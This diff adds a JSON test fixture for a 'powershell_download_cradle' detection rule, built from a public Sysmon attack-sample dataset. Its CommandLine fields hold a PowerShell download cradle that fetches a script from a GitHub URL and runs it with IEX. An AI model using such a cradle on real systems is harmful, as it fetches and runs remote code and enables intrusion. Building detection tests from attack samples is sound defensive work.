@@ -1,0 +1,45 @@
+{
+  "rule": "powershell_download_cradle",
+  "cases": [
+    {
+      "name": "DownloadFile followed by IEX",
+      "provenance": {
+        "kind": "public-dataset",
+        "dataset": "EVTX-ATTACK-SAMPLES",
+        "source": "https://github.com/sbousseaden/EVTX-ATTACK-SAMPLES/blob/master/AutomatedTestingTools/panache_sysmon_vs_EDRTestingScript.evtx",
+        "license": "GPL-3.0",
+        "changes": "Converted from EVTX to flat JSON."
+      },
+      "events": [
+        {
+          "EventID": 1,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "MSEDGEWIN10",
+          "Provider_Name": "Microsoft-Windows-Sysmon",
+          "TimeCreated": "2019-07-29T21:33:23.5075651Z",
+          "RuleName": "",
+          "UtcTime": "2019-07-29 21:33:23.380",
+          "ProcessGuid": "{747f3d96-6623-5d3f-0000-0010bc068800}",
+          "ProcessId": 3000,
+          "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "FileVersion": "10.0.17763.1 (WinBuild.160101.0800)",
+          "Description": "Windows PowerShell",
+          "Product": "Microsoft® Windows® Operating System",
+          "Company": "Microsoft Corporation",
+          "CommandLine": "powershell  -c \"(New-Object Net.WebClient).DownloadFile('https://raw.githubusercontent.com/op7ic/EDR-Testing-Script/master/Payloads/CradleTest.txt','Default_File_Path.ps1');IEX((-Join([IO.File]::ReadAllBytes('Default_File_Path.ps1')|ForEach-Object{[Char]$_})))\"",
+          "CurrentDirectory": "C:\\Windows\\system32\\",
+          "User": "MSEDGEWIN10\\IEUser",
+          "LogonGuid": "{747f3d96-6053-5d3f-0000-002082314100}",
+          "LogonId": "0x413182",
+          "TerminalSessionId": 1,
+          "IntegrityLevel": "High",
+          "Hashes": "SHA1=6CBCE4A295C163791B60FC23D285E6D84F28EE4C,MD5=7353F60B1739074EB17C5F4DDDEFE239,SHA256=DE96A6E69944335375DC1AC238336066889D9FFC7D73628EF4FE1B1B160AB32C,IMPHASH=741776AACCFC5B71FF59832DCDCACE0F",
+          "ParentProcessGuid": "{747f3d96-6623-5d3f-0000-001011f68700}",
+          "ParentProcessId": 5816,
+          "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+          "ParentCommandLine": "cmd  /c powershell -c \"(New-Object Net.WebClient).DownloadFile('https://raw.githubusercontent.com/op7ic/EDR-Testing-Script/master/Payloads/CradleTest.txt','Default_File_Path.ps1');IEX((-Join([IO.File]::ReadAllBytes('Default_File_Path.ps1')|ForEach-Object{[Char]$_})))\""
+        }
+      ]
+    }
+  ]
+}
